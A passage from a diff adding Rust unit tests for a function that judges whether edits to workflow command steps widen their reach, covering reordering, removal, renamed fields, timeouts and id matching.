+        let mut new = old.clone();
+        new.commands[1].before = CommandSlot::Author;
+        assert!(widens_reach(&old, &new));
+        // Moved from one review to another.
+        let mut old = old;
+        old.commands[0].before = before_review(&old, 0);
+        let mut new = old.clone();
+        new.commands[0].before = before_review(&old, 1);
+        assert!(widens_reach(&old, &new));
+    }
+
+    #[test]
+    fn a_removed_or_reordered_command_does_not_widen_reach() {
+        let presets = presets();
+        let old = with_commands(&presets);
+        let mut new = old.clone();
+        new.commands.remove(0);
+        assert!(!widens_reach(&old, &new));
+        new.commands.clear();
+        assert!(!widens_reach(&old, &new));
+        let mut new = old.clone();
+        new.commands.reverse();
+        assert!(!widens_reach(&old, &new));
+    }
+
+    /// A named change to make to a command step.
+    type CommandChange = (&'static str, fn(&mut CommandStep));
+
+    #[test]
+    fn a_changed_name_time_limit_or_stop_on_failure_does_not_widen_reach() {
+        let presets = presets();
+        let old = with_commands(&presets);
+        let changes: [CommandChange; 5] = [
+            ("name", |c| c.name = "Renamed".to_string()),
+            ("name cleared", |c| c.name.clear()),
+            ("timeout", |c| {
+                c.timeout_minutes = MAX_COMMAND_TIMEOUT_MINUTES
+            }),
+            ("timeout shortened", |c| c.timeout_minutes = 1),
+            ("stop on failure", |c| {
+                c.stop_on_failure = !c.stop_on_failure
+            }),
+        ];
+        for (what, change) in changes {
+            for index in 0..2 {
+                let mut new = old.clone();
+                change(&mut new.commands[index]);
+                assert_ne!(new, old, "{what} should change the workflow");
+                assert!(!widens_reach(&old, &new), "{what} of command {index}");
+            }
+        }
+    }
+
+    #[test]
+    fn a_command_is_matched_by_its_id_not_by_where_it_sits() {
+        let presets = presets();
+        let old = with_commands(&presets);
+        // The same two commands swapped in the list are not new.
+        let mut new = old.clone();
+        new.commands.swap(0, 1);
+        assert!(!widens_reach(&old, &new));
+        // One that took over the other's id with its own text is.
+        let mut new = old.clone();
+        new.commands[0].id = old.commands[1].id;
+        assert!(widens_reach(&old, &new));
+        // Commands that widen are caught beside harmless changes.
+        let mut new = old.clone();
+        new.name = "Renamed".to_string();
+        new.commands[0].name = "Renamed".to_string();
+        assert!(!widens_reach(&old, &new));
+        new.commands[1].command = "something else".to_string();
         assert!(widens_reach(&old, &new));
     }
 }
